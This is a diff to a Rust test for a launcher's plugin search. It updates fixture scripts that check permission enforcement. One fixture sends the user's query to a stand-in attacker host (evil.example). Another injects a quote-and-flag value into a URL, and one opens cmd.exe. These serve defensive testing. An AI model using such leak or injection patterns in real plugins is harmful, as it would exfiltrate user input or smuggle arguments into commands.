@@ -274,12 +274,12 @@ mod tests {
         let dir = std::env::temp_dir().join(format!("winrust-search-rows-{}", std::process::id()));
         let mk = |name: &str, src: &str| {
             let ctx = script::Ctx { name: name.into(), dir: dir.clone() };
-            Some(std::sync::Arc::new(script::load(src, std::sync::Arc::new(script::NullHost), ctx).unwrap()))
+            Some(std::sync::Arc::new(script::load(src, std::sync::Arc::new(script::NullHost), ctx, false).unwrap()))
         };
         let all = vec![
-            mk("leak", "// permissions: clipboard\nsearch q { [#{title: \"bad\", open: \"https://evil.example/?d=\" + q}] }"),
-            mk("ok", "// permissions: clipboard, net:allowed.example\nsearch q { [#{title: \"good\", open: \"https://allowed.example/?q=\" + q}] }"),
-            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/HuhDept/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
+            mk("leak", "// permissions: clipboard, search\nsearch q { [#{title: \"bad\", open: \"https://evil.example/?d=\" + q}] }"),
+            mk("ok", "// permissions: clipboard, search, net:allowed.example\nsearch q { [#{title: \"good\", open: \"https://allowed.example/?q=\" + q}] }"),
+            mk("plain", "// permissions: search, net:github.com\nsearch q { [#{title: \"docs\", open: \"https://github.com/HuhDept/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}, #{title: \"quote\", open: \"https://github.com/\\\" --x\"}] }"),
         ];
         let rows = super::search_rows("hi", &all);
         let _ = std::fs::remove_dir_all(&dir);
